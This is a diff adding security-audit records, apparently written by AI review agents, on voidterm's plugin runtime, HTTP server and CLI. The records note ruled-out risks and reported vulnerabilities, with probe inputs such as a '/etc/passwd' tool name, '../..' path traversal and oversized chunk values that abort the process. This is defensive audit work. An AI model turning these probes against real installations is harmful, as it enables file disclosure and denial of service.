+      "evidence": "Process records keyed by id with plugin owner compared in write/kill and filtered in list; stdin bounded queue (1MiB/64 items) with writer thread; stdout/stderr null, stdin piped, no inherited extra fds; waiter reaps via try_wait under a lock also taken by kill to avoid pid reuse signal races; plugin_stopped stops all owned children. Env inheritance is inherent to the granted `process` capability (plugin runs commands as the user; plugins are explicitly not OS-sandboxed), so not a boundary crossing. Tests cover cross-plugin rejection, zombie reaping and write-after-exit.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:11 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::http bearer token authentication (request.rs authorized/constant_time_eq)",
+      "risk_area": "token bypass, timing oracle, token leakage",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "authorized checks Authorization header (case-insensitive name, Bearer/bearer prefix) or query `token` (percent-decoded); comparison uses constant_time_eq over all bytes for equal-length inputs (only length mismatch returns early, leaking token length, not contents); empty token is normalized to None by RuntimeServices::http so an empty credential cannot satisfy auth; the server writes no access log and urls returned omit the token. GET/HEAD only, param checked before resolve_path. Live probes with missing/wrong token returned 403.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:24 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::http resolve_path canonicalize-then-open window",
+      "risk_area": "TOCTOU symlink swap between containment check and File::open",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed dynamically and filed as vuln-0026 (Medium 4.7). `serve_request` (crates/net/src/http/request.rs:90-105) gets `file_path` from `resolve_path` then calls `File::open(&file_path)` by name; `resolve_path` (lines 244-252) canonicalizes, checks `starts_with(&state.root)`, and stats the canonical path, with no O_NOFOLLOW, openat2 resolution, or held descriptor. A harness linked against the real `net::http::FileServer` served an in-root file normally and rejected a static outside symlink, but a racer thread swapping `target.txt` between regular file and symlink to an outside secret made the server return the outside secret in 64 requests (attempts=64 http200=28 leaks=2 swaps=10600; leaked body marker). Requires local write access inside the served root; a network-only client cannot create the racing entry; standard root containment is otherwise enforced (resolve_http_root restricts roots to project/data dir).",
+      "recorded_by": "Closure Validator Agent",
+      "recorded_at": "2026-12-30 14:04:24 UTC",
+      "updated_at": "2026-12-30 14:30:57 UTC",
+      "previous_outcomes": [
+        "needs_follow_up",
+        "reported"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin-runtime storage.rs + plugin::storage (per-plugin key-value store)",
+      "risk_area": "plugin storage isolation / path traversal",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Stores are keyed by PluginId (validated lowercase alnum . _ -, no `..`, max 64) under root/plugins/<id>; data lives in a single JSON map (keys are map keys, not file paths, with length/control-character validation and entry/size caps); save uses fsutil::write_atomic_private (0600 file, 0700 parent). No path is built from plugin-supplied key names.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:24 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidterm vt render CLI (app/src/vt_render.rs)",
+      "risk_area": "untrusted capture parsing, geometry limits, HTML output escaping",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "File/stdin path is user-supplied; read errors map to exit codes. Terminal::new rejects zero columns/rows ('a terminal needs at least one column and one row', exit 1) and rejects huge geometry with an error rather than aborting (65535x65535 -> 'libghostty-vt: out of memory', exit 1). HTML output escapes cell text (`<script>` became `&lt;script&gt;` and quotes/ampersands escaped). Output is terminal core rendering; no path operations beyond the explicit input file.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:24 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidterm plugin CLI list/validate/install/remove (app/src/plugin.rs)",
+      "risk_area": "path traversal via plugin id/dir, symlink package copy",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "remove validates id with PluginId::new before install::remove_global; validate/install load PluginManifest which validates id/entry; install_from_dir canonicalizes source, rejects symlinks inside packages (copy_dir checks symlink_metadata and errors on any symlink), caps files (10,000) and total bytes (512 MiB), stages to a temp dir and renames, re-reads the destination manifest; install global requires approval before start. Only CLI-supplied directory is read.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:24 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "CLI argument parsing and control subcommands (app/src/main.rs, app/src/control.rs sessions/last/note)",
+      "risk_area": "option injection / argument confusion / output injection",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "clap derives the subcommands; `run` and `note` use trailing_var_arg + allow_hyphen_values so `--` and hyphen-leading args reach the command/text as data; `sessions`/`last`/`note` only build JSON params and pretty-print returned JSON/plain text; `note` joins args into a message (no shell); no path or command is constructed from CLI values beyond the explicit `export --project/--out`, `vt render <file>`, `plugin` dir/id arguments. Existing app tests (13) pass.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Control socket single-instance claim and stale-socket handling (workspace/instance.rs bind/forward)",
+      "risk_area": "socket hijack / TOCTOU claim race",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "bind() attempts UnixListener::bind; on AddrInUse it connects to the existing path to distinguish a live app (returns Err so this process runs without claiming) from a stale socket (removes the path and rebinds). The socket lives in the user's runtime/data directory, so only same-user processes can plant entries; a same-user race could at worst leave one process's listener unlinked/without control service, which is not a cross-user privilege boundary. The client checks the `voidterm-ipc 1` greeting before sending.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidterm export --out write_out path handling (app/src/export.rs)",
+      "risk_area": "symlink follow on user-specified output path",
+      "outcome": "not_applicable",
+      "outcome_label": "Not applicable",
+      "evidence": "`--out` is chosen explicitly by the invoking user (or `-` for stdout); fs::write on that path follows symlinks by normal Unix semantics and the target is not attacker-selected by repository content. The repository-controlled asset directory/figure paths are covered separately under vuln-0004.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::http route normalization and prefix matching (request.rs normalize_route/split_target/resolve_path)",
+      "risk_area": "route confusion / prefix bypass / target parsing",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "normalize_route rejects missing leading '/', '?', '#', NUL and '..' segments and trims trailing '/'; request target must start with '/' (absolute-form rejected 400); after percent-decoding, non-route paths or paths missing the '/'-boundary after the route return 404; live probes /dlfoo/ok.txt -> 404, /dl//ok.txt -> 200 inside root, /dl%2fok.txt decodes to route path -> 200, /other/... -> 404. Route match happens on the decoded path before containment checks.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:04:37 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/plugin-host/src/supervisor/services.rs method-to-capability dispatch table",
+      "risk_area": "plugin RPC method reachable without required capability",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "SERVICES maps every constant in method::SERVICE_METHODS exactly once (unit test enforces count), handle_request looks up capability_for_method and checks running.capabilities (the granted subset) before dispatch, and unknown methods fall through to UI dispatch/method_not_found. UI/host methods are intentionally capability-free. No service family handler ignores the capability checked for its methods.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:07:52 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "events/subscribe granted event-kind whitelist",
+      "risk_area": "event-scope capability bypass (empty events list receives all events)",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0008. An events-granted plugin can send events/subscribe with an empty list; supervisor loop is vacuous and BusEvents builds EventFilter::all(), receiving command.submitted and other undeclared events (reproduced end to end).",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:07:52 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "events/unsubscribe subscription ownership",
+      "risk_area": "cross-plugin event subscription cancellation",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0014. BusEvents::unsubscribe ignores plugin id and calls global EventBus::unsubscribe(id); sequential ids let any events-granted plugin cancel other plugins' subscriptions.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:07:52 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "AppServices transfer RPC family (transfer/list, cancel, upload, download)",
+      "risk_area": "cross-plugin transfer ownership/isolation",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0013. AppServices::transfer discards the plugin id; TransferService records no owner and ids are sequential; list exposes all transfers, cancel stops any by id, plugin_stopped does not cancel that plugin's transfers.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:07:52 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "RuntimeServices listener/list inventory",
+      "risk_area": "cross-plugin listener metadata disclosure",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed with two PluginIds against RuntimeServices: an intruder's listener/list returned the owner's listener id/bind/wire/connections. Already filed by another agent as vuln-0006 (my report was deduplicated to it).",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:07:52 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "crates/ui/src/images.rs note image resolution and clipboard_item",
+      "risk_area": "Path traversal outside project root and unbounded file read from untrusted Markdown image URIs",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0018: images::resolve joins raw Markdown destinations with root.join (no canonicalization/containment) -> GPUI Resource::Path -> fs::read with no size cap; relative ../.. image URI reaches /dev/zero or arbitrary local image files. clipboard_item has the same unchecked join. Static trace only (GUI not run); confidence medium.",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:08:05 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Markdown image scheme URLs and absolute paths (images::resolve pass-through branch)",
+      "risk_area": "SSRF / file:// local read via ImageSource::from(String)",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "GPUI's From<String> for ImageSource maps URL-parseable strings to Resource::Uri (loaded via cx.http_client()) and non-URL strings to Resource::Embedded (asset source lookup). The application never installs an HTTP client, so gpui-pre defaults to NullHttpClient (always errors), and absolute POSIX paths are not URL-parseable and become embedded-asset lookups rather than fs::read. Only the relative root.join branch reaches Resource::Path/fs::read (reported in vuln-0018).",
+      "recorded_by": "VT Terminal Media Agent",
+      "recorded_at": "2026-12-30 14:08:05 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "transfer/upload chunk parameter (plugin_services -> TransferService -> engine)",
+      "risk_area": "untrusted numeric parameter causes host process abort (DoS)",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0012. chunk is cast u64->usize with no upper bound; validate only rejects 0; worker does vec![0u8; config.chunk]; 1<<62 aborts process (SIGABRT 134), usize::MAX panics worker leaving record running.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "tool/list and tool/path manifest tool name handling",
+      "risk_area": "tool cache path traversal / arbitrary file existence oracle",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0015. validate_tools only checks non-empty name; TOOL_LIST/TOOL_PATH call ToolManager::path without validate_name; absolute /etc/passwd name accepted, tool/list returns it as installed, tool/path returns it; install/remove correctly reject.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin command namespace ownership and RemovePlugin prefix cleanup",
+      "risk_area": "cross-plugin command hijack and deletion via dotted id prefix collision",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0016. is_in_namespace uses strip_prefix plus '.' check, command registry keyed by CommandId with replace, RemovePlugin filters by starts_with(format!(\"{plugin}.\")); plugin ids may be dot-prefixes of each other.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "sidebar plugin section/item rendering",
+      "risk_area": "cross-plugin sidebar item injection / owner misattribution",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0017. items_for filters only by section string across plugins; plugin_group discards item owner and passes section owner plugin to plugin_item_row for element ids and click dispatch.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin command default_keys and global keybinding registration",
+      "risk_area": "keystroke interception by zero-capability plugin",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0010. validate_command does not validate default_keys; register_plugin_command accepts any chord not in the core table, binds it in Workspace context, and GPUI key dispatch resolves bindings before terminal key listeners.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::transfer upload chunk allocation + plugin transfer/upload chunk parameter (engine.rs run_upload, plugin_services.rs)",
+      "risk_area": "unbounded memory allocation / plugin-triggered host process abort",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Validated with the net cache: chunk=1099511627776 (1 TiB) passes validate (only chunk==0 rejected), upload returns Ok(id), worker vec![0u8; config.chunk] fails allocation and aborts the whole process (SIGABRT/134); chunk=u64::MAX panics the worker with capacity overflow. Duplicate of existing report vuln-0012; no new report filed. Updated vuln-0012 to correct session-id reachability (term-<ULID> is random, so a valid session id requires terminal.read/events or another source).",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:08:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "ToolManager::path + plugin tool/list and tool/path manifest tool.name handling (crates/net/src/tools.rs, plugin-runtime/src/services.rs)",
+      "risk_area": "path traversal / arbitrary file existence oracle via unvalidated tool.name",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "ToolManager::path joins cache/<sha256>/<name> without validating name, and manifest validation only requires tool.name non-empty (tool.id is PluginId-safe, sha256 is 64-hex). Confirmed with a plugin-probe: a manifest tool named `/etc/passwd` makes tool/list return `installed: \"/etc/passwd\"` (Path::join replaces the base for absolute names) and tool/path echoes the joined path. However this is inert beyond a regular-file existence oracle: tool/install and tool/remove validate name via validate_name and reject `/etc/passwd` (\"unsafe tool name\"), no file content is read or written, no host execution path uses the returned path, and plugin code already runs unsandboxed as the user with direct filesystem access (documented v1 model: direct file I/O not gated), so the oracle crosses no real security boundary. Relative `../` traversal only resolves if the intermediate `<sha256>` cache directory exists. Filed as a hardening/code-hygiene issue only.",
+      "recorded_by": "IPC Net CLI Agent",
+      "recorded_at": "2026-12-30 14:08:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin approval fingerprint, grant narrowing, and project-local state isolation (plugin/src/install.rs, capability.rs, plugin-host lifecycle)",
+      "risk_area": "unapproved plugin start / capability grant widening / project-vs-global approval confusion",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: Capabilities::granted intersects the declaration with the grant (so a grant cannot widen); approve_with_grants rejects any grant capability not declared and records approval_fingerprint over package fingerprint + granted set; InstalledPlugin::is_approved requires state.approved == current package fingerprint and grant_fingerprint == approval_fingerprint(current, granted); Host::start calls find_installed -> refresh_discovery (re-hashes package) then rejects !is_approved and !enabled; project-local packages use state_key \"<id>@<projectroot>\" so a global approval never carries to a project package and vice versa; discovery fingerprints reject symlinks/unreadable packages (None -> never approved).",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:18 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin install/discovery filesystem safety (install.rs, manifest.rs)",
+      "risk_area": "path traversal, symlink escape, package-size abuse during install/discovery",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: PluginId::new restricts ids to lowercase ASCII/digits/._- and rejects \"..\"; install_from_dir canonicalizes source, validates manifest, copies to a temp dir via copy_children which rejects symlinks and non-file/dir entries and enforces MAX_PACKAGE_FILES/MAX_PACKAGE_BYTES, then renames atomically and re-validates the destination; manifest entry path rejects absolute/parent components and validate_in_dir canonicalizes and requires entry.starts_with(canonical plugin dir) and rejects symlink entry; PackageManifest::fingerprint rejects any symlink anywhere in the package (so a project package shipping a symlink is never approved).",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:18 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin storage (plugin/src/storage.rs, plugin-runtime/src/storage.rs)",
+      "risk_area": "cross-plugin storage access, key path traversal, unbounded growth",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: PluginStorage files live at data_dir/plugins/<PluginId>/storage.json where PluginId is path-safe; each RPC uses the supervisor-supplied plugin id (no key used as a path); MAX_KEY_BYTES 256, MAX_VALUE_BYTES 64KiB, MAX_TOTAL_BYTES 4MiB, MAX_KEYS 10k enforced on set and reload; saves use write_atomic_private (dir 0700, file 0600, temp+rename).",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:18 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "per-plugin ownership for runtime listeners, connections, HTTP servers, and processes (plugin-runtime services/processes)",
+      "risk_area": "plugin A mutating plugin B's listeners/connections/servers/processes",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: listener/stop checks listener_owners[id] == plugin; connection/close and attach_connection check the connection's listener owner; http/stop checks HttpServer.plugin; process/write/kill check process.plugin and process/list filters by plugin; plugin_stopped releases only that plugin's listeners, servers and processes. (Inventory disclosure via listener/list is tracked separately.)",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:18 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin HTTP file server (net/src/http.rs request.rs + plugin-runtime http/serve)",
+      "risk_area": "path traversal outside served root, symlink escape, token bypass on non-loopback bind",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: http/serve rejects non-loopback bind without a non-empty token; resolve_http_root canonicalizes and requires the root under project root or the plugin's own data dir; serve_request rejects NUL, percent-decodes once, resolve_path rejects \"..\" and backslash segments, canonicalizes the target and requires starts_with(canonical root), then metadata.is_file; token compare is constant-time and accepts bearer/query token; connection cap 32, IO timeouts, GET/HEAD only. Tests cover traversal, encoded traversal, and outside-root symlink rejection.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:18 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin declarative view tree validation and rendering (plugin/src/view.rs, ui/src/plugin_view/**)",
+      "risk_area": "HTML/URL/script injection, path injection via icons, resource exhaustion",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "validate_view enforces max depth 64, max 10k nodes, max 256KiB strings, max 8MiB total, unique valid ids, heading/grid/table/progress/selection constraints; Host::render re-validates every plugin render response and contribution validation validates settings-page views. Node has no HTML, image, or link/URL variant; Markdown/Text render as plain SharedString text via text_element; icon names are reduced to [a-z0-9-] rejecting path characters; TerminalNode only looks up an existing window session id and returns no data to the plugin. A view that fails validation renders a rejection panel instead of the tree.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:30 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "event subscription filter regex (auto::EventFilter::with_line_regex)",
+      "risk_area": "ReDoS / resource exhaustion from plugin-supplied regex",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named control: regex crate uses a finite-automaton engine with linear-time matching and default compiled-size limit; Regex::new rejects oversized patterns. Filter is capped by the 8MiB NDJSON line limit and only applied to Event::line() when present. No backtracking engine is used.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:30 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin manifest entrypoint, argv, and env execution (manifest.rs, plugin-host supervisor/spawn.rs)",
+      "risk_area": "entry path escape, shell/option injection, env override of host variables",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: Entrypoint::Path rejects empty/absolute/parent/root/prefix components and validate_in_dir canonicalizes inside the plugin dir, rejects symlinks, and verifies starts_with(dir); Entrypoint::Command is executed as an argv vector via Command::new(program).args(args) with no shell; manifest args are passed as separate argv items; env keys reject empty/'='/NUL and values reject NUL/whitespace? (NUL checked); host sets VOIDTERM_* after applying manifest env so those cannot be overridden; process cwd is the plugin dir. Plugin == untrusted code by design; this validates host-side framing only.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:30 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin contribution validation and host contribution registry (plugin/src/contribution.rs, plugin-host/src/registry.rs)",
+      "risk_area": "malformed/namespace-violating contributions, title/ID injection",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: contribution IDs are length/charset checked (no control/whitespace/slash), titles non-empty, command IDs reject control/whitespace/invalid chars and require lexical namespace membership, menu order bounded -1000..=1000, settings-page views validated; registry keys entries by (PluginId, ContributionKind, id) and HostUi gets the registering plugin id. (The lexical namespace prefix overlap and sidebar item scoping are reported separately as vuln-0016/vuln-0017.)",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:30 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin command context passed on command/invoke (ui/workspace/plugins/commands.rs, plugin_jobs.rs)",
+      "risk_area": "terminal selection disclosed to a plugin without terminal.read capability",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed capability-model violation and filed as vuln-0027 (Low 2.8). `plugin_command_context` (crates/ui/src/workspace/plugins/commands.rs:290-303) unconditionally sets `TerminalContext.selection` from `selection_snippet()`; `invoke_plugin_command` (commands.rs:531-554) serializes the whole context and submits it; `plugin_jobs.rs:100-119` forwards it verbatim as `command/invoke` params via `host.request`. The supervisor's capability check only applies to plugin→host `SERVICE_METHODS` (`dispatch.rs:32-46`), while `command/invoke` is host→plugin and `request_on` (rpc.rs:19-54) has no capability filter. Capability docs say `terminal.read` covers selections (capability.rs:157) and the dedicated `terminal/selection` RPC is gated by TerminalRead (services.rs:49-53); UI contributions require no capability and a zero-capability plugin can be approved (test `a_plugin_with_no_capabilities_can_be_approved`, workspace/plugins.rs:595). No runtime GUI execution; complete source trace, confidence medium.",
+      "recorded_by": "Closure Validator Agent",
+      "recorded_at": "2026-12-30 14:08:30 UTC",
+      "updated_at": "2026-12-30 14:29:39 UTC",
+      "previous_outcomes": [
+        "needs_follow_up",
+        "needs_follow_up"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "UI plugin services for terminal, session, clipboard, notes, and variables (ui/src/plugin_services.rs, workspace/plugins/services.rs)",
+      "risk_area": "capability mapping gaps and path traversal into project Markdown",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "Terminal/session/clipboard/notes/variables methods are dispatched only after the supervisor capability table check (TerminalRead/Write, Clipboard, Notes, Variables); terminals/clipboard are intentionally global within those grants. notes/append and notes/finding resolve the space through the project's scanned notes or create one via create_space, whose slugify keeps only alphanumeric characters/dashes and caps length, so a plugin-supplied space string cannot traverse paths; findings severity is allowlisted. Variables are documented project-level shared state and vars/define validates names with is_valid_name. Session connection attach is separately owner-checked by RuntimeServices.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "tool/install download and verification pipeline (net/src/tools.rs, plugin-runtime/src/fetch.rs)",
+      "risk_area": "tool name traversal, sha256/size bypass, decompression abuse, argv injection into curl",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: install/re remove call validate_url (https scheme, host present, no whitespace/control), validate_sha256 (64 hex), validate_name (single normal component, no separators/dot components), size 1..=512MiB; fetcher requires https and spawns curl with fixed args ending in \"--\" before the URL, --proto/--proto-redir =https, max redirs/time/filesize plus a hard read cap; downloaded bytes are re-hashed and compared to the pinned sha256 before any file is written; decompression supports only gzip with MAX_TOOL_BYTES+1 cap; writes use atomic temp+rename. (The tool/list and tool/path missing name validation is reported separately as vuln-0015.)",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin state, audit log, plugin log, and data directory permissions/atomic writes (plugin/src/fsutil.rs, plugin-host audit/spawn)",
+      "risk_area": "local-user read/write of approval state or plugin logs; partial state files",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: plugins.toml is written with fsutil write_atomic_private (private parent 0700, temp file 0600 with exclusive creation, sync, rename); audit.jsonl is created/appended with mode 0600 and private parent; plugin log dir 0700 and log file 0600; plugin data dir created 0700; plugin storage/vars.toml files 0600. Atomic replacement avoids partial state. Local same-user processes are outside the boundary.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin host restart/crash and concurrency lifecycle (supervisor/lifecycle.rs, rpc.rs, queue.rs)",
+      "risk_area": "restart race starting unapproved/changed package, cross-instance response forgery, unbounded queue memory",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: start_with_attempt re-runs find_installed (refresh_discovery rehashes package and checks is_approved/enabled) and reserves the id in the `starting` set before spawn; responses are matched by pending id and plugin id+generation; inbound/outbox queues are bounded by bytes and item counts and an unresponsive/flooding plugin is killed; stop marks dead before teardown, drops pending, and only the current instance cleans up; stale building of responses for another generation is ignored. (A stale GPUI keybinding after stop is covered under vuln-0010 remediation.)",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:08:55 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin settings capability review UI (ui/src/plugin_settings/**, workspace/plugins/rows.rs)",
+      "risk_area": "approval UI recording a broader grant than the user selected / approving empty grant",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "Named controls: CapabilityReview starts with exactly the manifest's requested capabilities and only collects those left checked; approve_plugin_with_grants refuses an empty selection whenever the plugin declares any capability; host.approve_with_grants rejects capabilities not declared and stores approval_fingerprint(current package fingerprint, granted capabilities); the card displays granted vs withheld capabilities from installed.granted_capabilities().",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:09:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "plugin command contributions and keybinding chord validation (plugin/src/contribution.rs, ui/src/shortcuts.rs, ui/src/workspace/plugins/commands.rs)",
+      "risk_area": "plugin command default_keys intercepting arbitrary terminal/editor keystrokes (duplicate guard)",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Reported as vuln-0010; already recorded under the more specific surface 'plugin command default_keys and global keybinding registration'. This row records the broader contribution/keybinding validation review: core-chord collisions are rejected, but no modifier requirement exists for plugin chords.",
+      "recorded_by": "Plugin Capability Agent",
+      "recorded_at": "2026-12-30 14:09:06 UTC",
